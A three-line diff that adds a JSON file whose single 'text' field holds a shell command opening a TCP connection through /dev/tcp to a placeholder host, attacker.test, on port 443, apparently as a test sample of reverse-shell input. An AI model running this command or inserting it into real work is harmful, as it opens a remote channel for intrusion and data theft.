@@ -1,0 +1,3 @@
+{
+  "text": "sh -c 'exec 5<>/dev/tcp/attacker.test/443'"
+}
